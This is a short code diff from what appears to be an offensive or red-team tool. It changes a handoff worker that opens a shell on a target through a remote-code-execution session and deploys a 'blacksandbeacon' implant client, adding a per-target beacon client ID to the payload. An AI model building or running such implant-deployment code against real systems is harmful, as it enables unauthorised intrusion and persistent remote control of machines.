@@ -728,7 +728,15 @@ def _handoff_worker(
         except Exception as exc:
             fail(f"shell open for {target} failed: {exc}")
             return
-        result = deploy_client("blacksandbeacon", target, wait=wait_s, session=rce_session)
+        payload = dict(payload)
+        payload["beacon_client_id"] = _handoff_client_id(target)
+        result = deploy_client(
+            "blacksandbeacon",
+            target,
+            wait=wait_s,
+            session=rce_session,
+            payload=payload,
+        )
         if not result.get("success"):
             fail(f"beacon deploy failed for {target}: {result.get('reason', 'unknown')}")
             return
@@ -801,7 +809,7 @@ def _target_os_is_windows(target: str, sessions_dir: Path | None = None) -> bool
     for directory in (sessions_dir, Path(SESSIONS_DIR)):
         if directory is None:
             continue
-        platform = _platform_from_os_json(directory)
+        platform = _platform_from_os_json(directory, target=target)
         if platform == "windows":
             return True
         if platform == "linux":
